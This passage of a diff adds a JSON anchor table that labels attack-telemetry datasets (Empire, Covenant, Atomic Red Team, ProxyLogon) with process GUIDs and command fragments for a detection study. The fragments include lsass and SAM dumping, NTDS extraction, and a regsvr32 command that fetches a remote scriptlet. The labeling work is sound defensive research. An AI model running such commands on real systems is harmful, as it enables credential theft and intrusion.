@@ -1,0 +1,894 @@
+{
+ "description": "Phase 3 anchor table (docs/diagnostic_study_plan.md section 7, items 11-12). Drafted per file by generative AI (Claude Code subagents, model Claude Opus 5.5, Anthropic) from build/label_refine/survey listings only (no label-audit judgments); every anchor checked by program to match and guid anchors to be unique. Author reviewed all 61 entries against the raw events (item 34, results/diagnostics/label_audit/anchor_review.csv): 57 confirmed, 2 changed (guid anchors a672-5f52-4b01 in the WMI subscription file and f6d1-5fdd-a497 in the scheduled-task modification file removed), 2 undecidable (the two Covenant files without anchors, which stay all background).",
+ "files": {
+  "cmd_bitsadmin_download_psh_script_2020-10-2302365189.json": {
+   "technique": "T1197",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "bitsadmin.exe /transfer",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "-s BITS",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "bitsadmin /transfer downloads T1197.md to bitsadmin1_flag.ps1; the BITS service host (svchost -k netsvcs -p -s BITS) is started by services.exe 45 ms later to perform this job, so it is anchored as the process carrying out the transfer. Other svchosts are background."
+  },
+  "cmd_discover_iexplorer_version_registry_2020-10-2123281491.json": {
+   "technique": "T1518",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "Internet Explorer\" /v svcVersion",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "reg query of HKLM\\Software\\Microsoft\\Internet Explorer svcVersion; parent cmd fc2f is not a sequence."
+  },
+  "cmd_dumping_ntds_dit_file_ntdsutil.json": {
+   "technique": "T1003.003",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "ac i ntds",
+     "host": "DC01"
+    }
+   ],
+   "confidence": "high",
+   "notes": "ntdsutil \"ac i ntds\" \"ifm\" \"create full C:\\Windows\\Temp\\ntds_T1003\" run from an interactive cmd.exe on DC01. The parent cmd.exe (operator shell from explorer) and the VSS services (VSSVC, swprv) it triggers are not anchored."
+  },
+  "cmd_dumping_ntds_dit_file_volume_shadow_copy.json": {
+   "technique": "T1003.003",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "3772-64b8-b003",
+     "host": "DC01",
+     "why": "interactive cmd.exe (from explorer) with generic command line; parent of vssadmin create shadow and reg save HKLM\\SYSTEM"
+    },
+    {
+     "type": "cmd",
+     "value": "vssadmin.exe create shadow",
+     "host": "DC01"
+    },
+    {
+     "type": "cmd",
+     "value": "reg save HKLM\\SYSTEM",
+     "host": "DC01"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Attacker cmd shell 3772 runs vssadmin create shadow /for=C: and reg save HKLM\\SYSTEM (the ntds.dit copy is a cmd builtin). VSSVC/swprv svchost started by services are service side effects, not anchored."
+  },
+  "cmd_lsass_memory_dumpert_syscalls_2020-10-1822561997.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "ff60-5f8c-2f04",
+     "host": "WORKSTATION5",
+     "why": "cmd.exe used by the operator to launch Outflank-Dumpert.exe"
+    }
+   ],
+   "confidence": "high",
+   "notes": "cmd.exe ff60 launches Outflank-Dumpert.exe (lsass dump via direct syscalls); dumpert is a descendant. lsass itself is a target, not anchored."
+  },
+  "cmd_mshta_javascript_getobject_sct_2020-10-2202214475.json": {
+   "technique": "T1218.005",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "GetObject('script:",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "mshta.exe javascript:GetObject('script:...mshta.sct') spawns calc.exe. UWP Calculator.exe/camsvc/RuntimeBroker launched via svchost are side effects, not anchored."
+  },
+  "cmd_mshta_vbscript_execute_psh_2020-10-2202580804.json": {
+   "technique": "T1218.005",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "mshta vbscript:Execute",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "mshta runs inline VBScript that launches powershell Get-Service sysmon (plus conhost); parent cmd.exe has no sequence."
+  },
+  "cmd_netsh_fw_mod_open_ports_2020-10-2100191105.json": {
+   "technique": "T1562.004",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "netsh advfirewall firewall",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Two netsh advfirewall add/delete rule 'atomic testing' processes; parent cmd b6a7 is not a sequence in the file."
+  },
+  "cmd_psexec_lsa_secrets_dump_2020-10-1903305471.json": {
+   "technique": "T1003.004",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "PsExec.exe -accepteula -s reg save",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "PSEXESVC.exe",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "PsExec.exe -s runs reg save HKLM\\security\\policy\\secrets; PSEXESVC.exe (spawned by services.exe, not linked to the source tree) launches reg.exe and conhost, which propagate."
+  },
+  "cmd_sam_copy_esentutl_2020-10-1900290001.json": {
+   "technique": "T1003.002",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "esentutl.exe /y /vss",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "esentutl /y /vss copies the SAM hive; vssvc/System activity is a service side effect and not anchored."
+  },
+  "cmd_seatbelt_group_user_2020-11-0216391814.json": {
+   "technique": "T1087.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "7a5f-5fa0-b74c",
+     "host": "WORKSTATION5",
+     "why": "cmd.exe that launches Seatbelt.exe (no creation event, generic image)"
+    },
+    {
+     "type": "cmd",
+     "value": "Seatbelt.exe -group=user",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "cmd 7a5f launches Seatbelt.exe -group=user. MsMpEng and WmiPrvSE are background (WmiPrvSE may serve Seatbelt WMI queries but is not anchored per rules)."
+  },
+  "cmd_service_mod_fax_2020-10-2120454410.json": {
+   "technique": "T1543.003",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "sc config Fax",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "sc start Fax",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "T1543.003 Test",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "sc config/start Fax point the Fax service binPath to powershell; services.exe launches powershell -c write-host 'T1543.003 Test' (anchored by its own command line); the binPath is then restored. The parent cmd.exe shell is not anchored."
+  },
+  "cmd_sharpview_pcre_net_2020-10-2920232423.json": {
+   "technique": "T1018",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "SharpView.exe",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "SharpView.exe Get-ObjectAcl launched from cmd.exe (5cde-5f9b-7501, no sequence in file)."
+  },
+  "cmd_userinitmprlogonscript_batch_2020-10-1922471810.json": {
+   "technique": "T1037.001",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "UserInitMprLogonScript",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "REG.exe ADD HKCU\\Environment /v UserInitMprLogonScript ... art.bat is the attack. Its parent cmd.exe (4eb6-5f8e-0008, no creation event, likely the test-runner shell) is not anchored."
+  },
+  "covenant_getdomaingroup_ldap_searchrequest_domain_admins_2020-09-22141005.json": {
+   "technique": "T1069.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "3d7f-5f6a-b603",
+     "host": "WORKSTATION5",
+     "why": "GruntHTTP.exe Covenant implant performing the LDAP domain-group query in-process"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Only GruntHTTP.exe (Covenant grunt) is attack-related; GetDomainGroup runs as an in-process LDAP search. lsass/svchost/OfficeClickToRun are background."
+  },
+  "covenant_installutil_2020-09-19211702.json": {
+   "technique": "T1218.004",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "0266-5f65-540c",
+     "host": "WORKSTATION5",
+     "why": "Covenant GruntHTTP.exe implant, parent of cmd.exe running InstallUtil /u GruntHTTP.dll"
+    }
+   ],
+   "confidence": "high",
+   "notes": "GruntHTTP -> cmd.exe -> InstallUtil.exe /u c:\\ProgramData\\GruntHTTP.dll; all covered as descendants."
+  },
+  "covenant_lolbin_wuauclt_createremotethread_2020-10-12183248.json": {
+   "technique": "T1055.003",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "d7e5-5f84-0d01",
+     "host": "WORKSTATION5",
+     "why": "Covenant GruntHTTP.exe implant, parent of the cmd.exe running wuauclt /UpdateDeploymentProvider"
+    }
+   ],
+   "confidence": "high",
+   "notes": "GruntHTTP -> cmd -> wuauclt.exe loading SimpleInjection.dll -> notepad.exe, with CreateRemoteThread from wuauclt into notepad; all covered by descendant/CRT propagation."
+  },
+  "covenant_persiststartup_2019-12-05044154.json": {
+   "technique": "T1547.001",
+   "anchors": [],
+   "confidence": "none",
+   "notes": "No process creations, no 4104, no CreateRemoteThread; only svchost/lsass/DFSR/dns/winhup (winhup.exe appears on all hosts in another file, i.e. background). The Covenant grunt writing to the Startup folder is not visible."
+  },
+  "covenant_persistwmi_2019-12-05044734.json": {
+   "technique": "T1546.003",
+   "anchors": [],
+   "confidence": "none",
+   "notes": "No Sysmon 1 events, no 4104 blocks, no grunt process; all sequence processes are svchost/lsass/dns/DFSR/unsecapp background on several hosts. The WMI subscription activity is not attributable to any process in this file."
+  },
+  "covenant_psremoting_command_2020-08-06115603.json": {
+   "technique": "T1021.006",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "7d2a-5f2b-6003",
+     "host": "WORKSTATION5",
+     "why": "Covenant GruntHTTP.exe implant on the source host issuing the PSRemoting command"
+    },
+    {
+     "type": "cmd",
+     "value": "wsmprovhost.exe -Embedding",
+     "host": "WORKSTATION6"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "GruntHTTP on WORKSTATION5 starts a PS remoting session; on WORKSTATION6 a wsmprovhost.exe is created at 15:56:22 for the session. No child processes of wsmprovhost are visible, so the executed command itself is not observed."
+  },
+  "covenant_psremoting_grunt_2019-12-05014931.json": {
+   "technique": "T1021.006",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "624d-5de8-0000",
+     "host": "HR001",
+     "why": "wsmprovhost.exe created for the PSRemoting session; parent of the grunt launcher powershell"
+    },
+    {
+     "type": "cmd",
+     "value": "sv o (New-Object IO.MemoryStream)",
+     "host": "HR001"
+    },
+    {
+     "type": "guid",
+     "value": "5898-5de8-0000",
+     "host": "IT001",
+     "why": "powershell on source host IT001 active 0.2s before the remote wsmprovhost spawn; presumed source Covenant grunt issuing the PSRemoting command"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "On HR001, wsmprovhost.exe (624d) spawns a hidden powershell with a Deflate/base64 Covenant grunt stager; this part is clear. The source-side grunt on IT001 (powershell 5898) is inferred only from timing; gpupdate/Search/svchost activity is background."
+  },
+  "credential_access_lsass_memory_psh_lsass_memory_dump_comsvcs_2020-10-18T19500924.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "d445-5f8c-2c03",
+     "host": "WORKSTATION5",
+     "why": "powershell.exe that launches rundll32 comsvcs.dll MiniDump of lsass (pid 756)"
+    }
+   ],
+   "confidence": "high",
+   "notes": "powershell d445 -> rundll32 comsvcs.dll MiniDump 756 ... lsass-comsvcs.dmp full."
+  },
+  "credential_dumping_sam_reg_cmd_save_cmd_sam_copy_esentutl_2020-10-1900290001.json": {
+   "technique": "T1003.002",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "esentutl.exe /y /vss",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "esentutl.exe copies SAM via VSS; its parent cmd.exe (15ba-5f8d-e204) has no sequence. vssvc/svchost activity triggered by the copy is not anchored as it is a system service."
+  },
+  "empire_dllinjection_LoadLibrary_CreateRemoteThread_2020-07-22000048.json": {
+   "technique": "T1055.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "b239-5f17-5307",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent (pid 9076); source of CreateRemoteThread into notepad.exe"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Sysmon 8 shows powershell.exe [b239-5f17-5307] (Empire agent) creating a remote thread in notepad.exe [b9b5-5f17-7307]; notepad is picked up by CRT propagation. MORDORDC pid 1156 script blocks are DSC/CIM modules under WmiPrvSE (background)."
+  },
+  "empire_enable_rdp_2019-05-18203650.json": {
+   "technique": "T1021.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "50b2-5ce0-0000",
+     "host": "WECserver",
+     "why": "Empire powershell agent; parent of reg add fDenyTSConnections, netsh firewall remotedesktop, reg add UserAuthentication"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent powershell 50b2-5ce0-0000 runs reg.exe/netsh.exe to enable RDP. TermService/UmRdpService/SessionEnv svchosts started by services.exe as a consequence are not anchored; the other powershell (4cfe) and notepad have no visible link to the attack."
+  },
+  "empire_invoke_runas_2019-05-18204300.json": {
+   "technique": "T1134.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "50b2-5ce0-0000",
+     "host": "WECserver",
+     "why": "Empire powershell agent (pid 5452), parent of cmd /c autoupdate.vbs"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Agent 50b2 launches cmd /c autoupdate.vbs -> wscript -> new Empire stager powershell (4104 pid 5204) under alternate credentials; all are descendants. Long-running powershell 4cfe and notepad 652c (from 05-07) not anchored."
+  },
+  "empire_launcher_sct_regsvr32_2020-07-21232741.json": {
+   "technique": "T1218.010",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "launcher.sct",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "regsvr32 /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll spawns the Empire stager powershell (pid 9076, 4104 block matches) and conhost; descendants propagate. The launching interactive powershell (pid 8648, 89dc-5f17-1006) forms no sequence."
+  },
+  "empire_launcher_vbs_2020-09-04160940.json": {
+   "technique": "T1059.005",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "launcher.vbs",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "wscript.exe launcher.vbs spawns the Empire stager powershell (pid 2316, 4104 matches) which later runs whoami; all descendants propagate."
+  },
+  "empire_mimikatz_extract_keys_2020-09-22033608.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "a92a-5f69-7e02",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent (parent of whoami /user); mimikatz runs in-memory in it"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent powershell a92a-5f69-7e02 on WORKSTATION5 is the only attack process (child whoami /user); mimikatz executes in-memory against lsass, which is not anchored. WORKSTATION6 telemetry (CompatTelRunner etc.) is background."
+  },
+  "empire_mimikatz_opth_2019-03-19131123.json": {
+   "technique": "T1550.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "2065-5c91-0000",
+     "host": "WECserver",
+     "why": "Empire powershell agent (pid 7644), parent of whoami /user and the cmd.exe spawned by mimikatz sekurlsa::pth"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "Agent 2065 spawns whoami /user and cmd.exe (the pth process; seclogon svchost starts at the same moment). Second powershell 1a98 (pid 4312) has no visible link and was not anchored."
+  },
+  "empire_mimikatz_sam_access_2020-09-22041117.json": {
+   "technique": "T1003.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "a92a-5f69-7e02",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent, parent of whoami /user; runs mimikatz lsadump::sam in memory"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "Agent a92a spawns whoami /user (Empire module prelude). SDXHelper/OfficeClickToRun/WmiPrvSE are background."
+  },
+  "empire_persistence_registry_modification_run_keys_elevated_user_2020-07-22001847.json": {
+   "technique": "T1547.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "b239-5f17-5307",
+     "host": "WORKSTATION5",
+     "why": "only powershell in the file; Empire agent writing the Run key"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "No creations or 4104; the registry write is done in memory by the Empire agent, identified as the sole powershell process b239 on WORKSTATION5."
+  },
+  "empire_persistence_registry_modification_run_keys_standard_user_2020-09-04030609.json": {
+   "technique": "T1547.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "e699-5f51-4601",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent (pid 5376) active just before the reboot; only plausible writer of the Run key"
+    }
+   ],
+   "confidence": "low",
+   "notes": "No attack command lines or agent 4104 blocks; the file is dominated by a WORKSTATION5 reboot (smss/wininit/services/Azure agent) with no user logon, so the Run-key payload never executes. Anchored the pre-existing powershell e699 as the Empire agent; a second powershell e68f (2 tokens) was left out as unclear."
+  },
+  "empire_powerdump_sam_access_2020-09-22042230.json": {
+   "technique": "T1003.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "a92a-5f69-7e02",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent running powerdump; parent of the csc.exe/cvtres.exe compilations of the in-memory module"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Agent a92a compiles C# helpers (csc/cvtres) while running the powerdump module to read SAM; all child compilers are descendants."
+  },
+  "empire_psexec_dcerpc_tcp_svcctl_2020-09-20121608.json": {
+   "technique": "T1569.002",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "powershell -noP -sta -w 1 -enc",
+     "host": "WORKSTATION6"
+    },
+    {
+     "type": "guid",
+     "value": "7dfc-5f67-de11",
+     "host": "WORKSTATION5",
+     "why": "powershell.exe on source host without creation event; likely the Empire agent issuing the psexec module"
+    }
+   ],
+   "confidence": "high",
+   "notes": "On WORKSTATION6 services.exe launches cmd.exe /C start /b powershell -noP -sta -w 1 -enc (Empire launcher via service), which spawns the stager (4104 pid 4312) and whoami. The source-side agent on WORKSTATION5 is identified only as the lone powershell.exe there (medium for that anchor)."
+  },
+  "empire_psinject_PEinjection_2020-08-07143205.json": {
+   "technique": "T1055.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "9de2-5f2d-2208",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent that issues ~90 CreateRemoteThread events into notepad.exe (PE injection)"
+    },
+    {
+     "type": "guid",
+     "value": "9db9-5f2d-1a08",
+     "host": "WORKSTATION5",
+     "why": "injected notepad.exe (pid 2576) which then runs the Empire stager script blocks (4104 pid 2576)"
+    }
+   ],
+   "confidence": "high",
+   "notes": "powershell 9de2 performs repeated CreateRemoteThread into notepad 9db9; notepad's pid 2576 carries the Empire stager 4104 block, confirming successful injection. notepad would also be reached via Sysmon 8 propagation."
+  },
+  "empire_psremoting_stager_2020-09-20170827.json": {
+   "technique": "T1021.006",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "c4f4-5f67-a607",
+     "host": "WORKSTATION6",
+     "why": "wsmprovhost.exe created for the PSRemoting session; parent of the Empire stager powershell"
+    },
+    {
+     "type": "guid",
+     "value": "7dfc-5f67-de11",
+     "host": "WORKSTATION5",
+     "why": "source-side Empire powershell agent issuing the PSRemoting command"
+    }
+   ],
+   "confidence": "high",
+   "notes": "wsmprovhost on WORKSTATION6 spawns powershell -noP -sta -w 1 -enc (Empire stager, 4104 pid 10116) which runs whoami; the source agent on WORKSTATION5 is the only powershell there (medium certainty for that anchor)."
+  },
+  "empire_schtasks_creation_execution_elevated_user_2020-09-21175806.json": {
+   "technique": "T1053.005",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "20ca-5f69-0c01",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent; parent of schtasks /Create MordorElevated and shutdown /r"
+    },
+    {
+     "type": "cmd",
+     "value": "MordorElevated",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent powershell (20ca-5f69-0c01) creates ONLOGON SYSTEM task MordorElevated via schtasks.exe and then reboots the host with shutdown.exe /r. No post-reboot task-launched powershell is visible in Sysmon 1; the remaining ~280 sequences (ngen, Defender, boot/logon processes) are background."
+  },
+  "empire_schtasks_creation_standard_user_2020-09-21031526.json": {
+   "technique": "T1053.005",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "5253-5f68-9a14",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent; parent of schtasks /Create MordorSchtask"
+    },
+    {
+     "type": "cmd",
+     "value": "MordorSchtask",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent powershell 5253-5f68-9a14 creates the daily task MordorSchtask with schtasks.exe; the task's execution is not visible. Schedule svchost and others are background."
+  },
+  "empire_scm_dll_hijack_ikeext_2019-04-03133337.json": {
+   "technique": "T1574.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "f53b-5ca2-0000",
+     "host": "WECserver",
+     "why": "Empire powershell agent, parent of sc.exe \\\\HR001 stop/query/start IKEEXT"
+    },
+    {
+     "type": "cmd",
+     "value": "-s IKEEXT",
+     "host": "WECserver"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Agent f53b runs sc.exe stop/query/start IKEEXT; the restarted IKEEXT svchost (effa) loads the hijacked DLL and spawns net.exe/net1 'user demo ... /add' (included as descendants). Other powershell bc60 is not linked to the attack."
+  },
+  "empire_shell_net_local_users_2020-09-21192606.json": {
+   "technique": "T1087.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "2f95-5f69-5f01",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent, parent of net.exe user"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent runs net user -> net1 user. WORKSTATION6 WmiPrvSE/sppsvc creations are background."
+  },
+  "empire_shell_net_localgroup_administrators_2020-09-21191843.json": {
+   "technique": "T1069.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "2f95-5f69-5f01",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent, parent of net.exe localgroup Administrators"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent runs net localgroup Administrators -> net1; both descendants."
+  },
+  "empire_shell_reg_dump_sam_2020-09-22042823.json": {
+   "technique": "T1003.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "a92a-5f69-7e02",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent, parent of reg.exe save HKLM\\sam"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Empire agent spawns reg save HKLM\\sam sam."
+  },
+  "empire_smbexec_dcerpc_smb_svcctl_2020-09-20025716.json": {
+   "technique": "T1569.002",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "powershell -noP -sta -w 1 -enc",
+     "host": "WORKSTATION6"
+    },
+    {
+     "type": "guid",
+     "value": "f6f9-5f66-b410",
+     "host": "WORKSTATION5",
+     "why": "powershell.exe on source host without creation event; likely the Empire agent issuing the smbexec module"
+    }
+   ],
+   "confidence": "high",
+   "notes": "services.exe on WORKSTATION6 runs cmd /C cmd /C start /b powershell -noP -sta -w 1 -enc (smbexec service), yielding the Empire stager (4104 pid 1152) and whoami. CollectGuestLogs 'cmd' on WORKSTATION5 is Azure background and not matched. Source agent anchor is inferred."
+  },
+  "empire_uac_shellapi_fodhelper_2020-09-04032946.json": {
+   "technique": "T1548.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "e80d-5f51-2501",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent (pid 1376), parent of whoami /groups and both fodhelper.exe launches"
+    }
+   ],
+   "confidence": "high",
+   "notes": "Agent e80d runs whoami /groups then fodhelper.exe; fodhelper spawns powershell reading the HKCU registry payload, which launches the elevated Empire stager (4104 pids 7820, 3936) and whoami. All are descendants of the anchor."
+  },
+  "empire_wdigest_downgrade_2019-05-18201922.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "50b2-5ce0-0000",
+     "host": "WECserver",
+     "why": "Empire powershell agent (pid 5452), the same agent that issues commands in the invoke_runas run 20 minutes later"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "The WDigest UseLogonCredential registry change is made in memory by the agent; no command lines or 4104. Agent identity inferred from the companion dataset; powershell 4cfe and notepad 652c are also candidates."
+  },
+  "empire_wmi_dcerpc_wmi_IWbemServices_ExecMethod_2020-09-21001437.json": {
+   "technique": "T1047",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "ca61-5f67-ec12",
+     "host": "WORKSTATION5",
+     "why": "Empire powershell agent on the source host issuing the WMI Win32_Process Create call"
+    },
+    {
+     "type": "cmd",
+     "value": "-noP -sta -w 1 -enc",
+     "host": "WORKSTATION6"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "On WORKSTATION6 WmiPrvSE spawns an Empire stager powershell (-noP -sta -w 1 -enc, 4104 pid 9804) which runs whoami; the source agent on WORKSTATION5 is identified only as the sole powershell there. MORDORDC 4104 pid 4608 is DSC background."
+  },
+  "empire_wmi_local_event_subscriptions_elevated_user_2020-09-04164306.json": {
+   "technique": "T1546.003",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "powershell.exe -NonI -W hidden -enc",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "guid",
+     "value": "a695-5f52-5501",
+     "host": "WORKSTATION5",
+     "why": "powershell.exe without creation event active right before the reboot; likely the (elevated) Empire agent that registered the WMI event subscription"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "After the WORKSTATION5 reboot, WmiPrvSE spawns an Empire stager (powershell -NonI -W hidden -enc, pid 7480 matches the 4104 stager block) which later runs whoami; this is the subscription firing. The pre-reboot agents that created the subscription are guessed from the two powershell.exe processes without creation events (no direct evidence)."
+  },
+  "msf_record_mic_2020-06-09225055.json": {
+   "technique": "T1123",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "4a2d-5ee0-0104",
+     "host": "WORKSTATION6",
+     "why": "only user-level candidate (powershell, pid 3060) appearing at the moment audiodg.exe starts; presumed meterpreter host process running record_mic"
+    }
+   ],
+   "confidence": "low",
+   "notes": "No attack command lines in Sysmon 1 and no 4104 blocks. powershell.exe 4a2d-5ee0-0104 on WORKSTATION6 first appears at 02:51:54.5, just before audiodg.exe (audio engine, 02:51:54.6), consistent with a meterpreter session in powershell opening the microphone; this is a guess. audiodg itself is not anchored."
+  },
+  "proxylogon_ssrf_rce_poc_2021-03-14T01401970.json": {
+   "technique": "T1190",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "public-poc.py",
+     "host": "MXS01"
+    },
+    {
+     "type": "cmd",
+     "value": "cmd /c whoami",
+     "host": "MXS01"
+    }
+   ],
+   "confidence": "high",
+   "notes": "python public-poc.py drives the SSRF/RCE; the exploited w3wp (09da) spawns cvtres (webshell compile) and two 'cmd /c whoami' -> whoami. w3wp itself is not anchored since it also serves benign Exchange traffic; cvtres left out as an ambiguous compile artifact."
+  },
+  "psh_cmstp_execution_bypassuac_2020-10-2201543213.json": {
+   "technique": "T1218.003",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "1e6c-5f91-c712",
+     "host": "WORKSTATION5",
+     "why": "powershell that executes the atomic test and launches cmstp.exe"
+    },
+    {
+     "type": "cmd",
+     "value": "T1218.003_uacbypass.inf",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "3E5FC7F9-9A51-4367-9063-A120244FBEC7",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "powershell runs cmstp.exe /s T1218.003_uacbypass.inf /au; the CMSTPLUA COM elevation dllhost (Processid {3E5FC7F9-...}, spawned by svchost DcomLaunch) then spawns elevated cmd.exe -> whoami. MsMpEng activity is not anchored."
+  },
+  "psh_control_panel_execution_2020-10-2201312134.json": {
+   "technique": "T1218.002",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "calc.cpl",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "guid",
+     "value": "1872-5f91-5c12",
+     "host": "WORKSTATION5",
+     "why": "powershell that executes the atomic test and launches control.exe calc.cpl"
+    }
+   ],
+   "confidence": "high",
+   "notes": "powershell (1872-5f91-5c12) runs control.exe C:\\ProgramData\\calc.cpl -> rundll32 Control_RunDLL -> cmd /c calc.exe. The UWP Calculator.exe/camsvc/RuntimeBroker launched via svchost are side effects and not anchored."
+  },
+  "psh_input_capture_promptforcreds_2020-10-2001320841.json": {
+   "technique": "T1056.002",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "763d-5f8e-e708",
+     "host": "WORKSTATION5",
+     "why": "only powershell in the file, issuing the credential prompt"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "No creations or 4104; the prompt is issued by the sole powershell session 763d."
+  },
+  "psh_lsass_memory_dump_comsvcs_2020-10-18T19500924.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "d445-5f8c-2c03",
+     "host": "WORKSTATION5",
+     "why": "powershell that spawns rundll32 comsvcs.dll MiniDump"
+    },
+    {
+     "type": "cmd",
+     "value": "comsvcs.dll MiniDump",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "powershell d445 runs rundll32 comsvcs.dll MiniDump 756 (lsass) to a temp .dmp."
+  },
+  "psh_mavinject_dll_notepad_2020-10-2121410529.json": {
+   "technique": "T1055.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "e287-5f90-cc10",
+     "host": "WORKSTATION5",
+     "why": "powershell.exe that launches notepad.exe and mavinject.exe /INJECTRUNNING C:\\ProgramData\\T1055.dll"
+    }
+   ],
+   "confidence": "high",
